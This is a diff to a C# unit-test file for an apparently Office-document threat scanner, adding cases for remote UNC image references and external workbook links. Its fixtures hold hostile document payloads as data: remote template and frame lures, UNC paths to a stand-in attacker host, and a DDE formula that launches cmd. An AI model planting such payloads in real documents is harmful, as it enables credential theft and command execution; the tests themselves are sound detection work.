@@ -227,6 +227,7 @@ public sealed class LegacyOfficeTests
     [InlineData("a.doc", "<pkg:package xmlns:pkg='http://schemas.microsoft.com/office/2006/xmlPackage'><pkg:part pkg:name='/word/run.js'><pkg:binaryData>eD0x\n</pkg:binaryData></pkg:part></pkg:package>", "NL-YARA-017")]
     [InlineData("a.doc", "<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:docPr><w:attachedTemplate w:val='\\\\files.sign-in.cfd\\share\\a.dotm'/></w:docPr></w:wordDocument>", "NL-YARA-016")]
     [InlineData("a.doc", "<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:frame><w:sourceFileName w:val='https://files.sign-in.cfd/a.htm'/></w:frame></w:wordDocument>", "NL-YARA-016")]
+    [InlineData("a.doc", "<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml' xmlns:v='urn:schemas-microsoft-com:vml'><v:imagedata src='\\\\files.sign-in.cfd\\a.png'/></w:wordDocument>", "NL-YARA-022")]
     [InlineData("a.xml", "<?xml version='1.0'?><Workbook xmlns='urn:schemas-microsoft-com:office:spreadsheet' xmlns:ss='urn:schemas-microsoft-com:office:spreadsheet'><Cell ss:Formula=\"=cmd|'/c calc'!A0\"/></Workbook>", "NL-YARA-020")]
     public void DocumentAsText_IsReadLikeADocument(string name, string content, string rule) =>
         Assert.Contains(Analyze(name, Encoding.ASCII.GetBytes(content)).MatchedRules, r => r.RuleId == rule);
@@ -257,6 +258,15 @@ public sealed class LegacyOfficeTests
             Assert.Equal((verdict, verdict == ThreatVerdict.Suspicious), (result.Verdict, result.MatchedRules.Any(r => r.RuleId == "NL-YARA-022")));
         });
     }
+
+    /// <summary>Excel asks before it reads another file, and also notes where it has saved this one.</summary>
+    [Theory]
+    [InlineData("<worksheet><c><f>'\\\\files.sign-in.cfd\\share\\[a.xlsx]b'!A1</f></c></worksheet>", ThreatVerdict.Unknown)]
+    [InlineData("<connections><connection odcFile='\\\\files.sign-in.cfd\\share\\a.odc'/></connections>", ThreatVerdict.Unknown)]
+    [InlineData("<workbook><absPath url='\\\\fs01.contoso.com\\finance\\'/></workbook>", ThreatVerdict.Benign)]
+    [InlineData("<worksheet><c><f>SUM(A1:A3)</f></c></worksheet>", ThreatVerdict.Benign)]
+    public void OtherFileInAWorkbook_IsOnlyAGap(string part, ThreatVerdict verdict) =>
+        Assert.Equal(verdict, Analyze("a.xml", Encoding.ASCII.GetBytes($"<p:package xmlns:p='http://schemas.microsoft.com/office/2006/xmlPackage'>{part}</p:package>")).Verdict);
 
     /// <summary>Office installs the program that a property of the document names.</summary>
     [Fact]
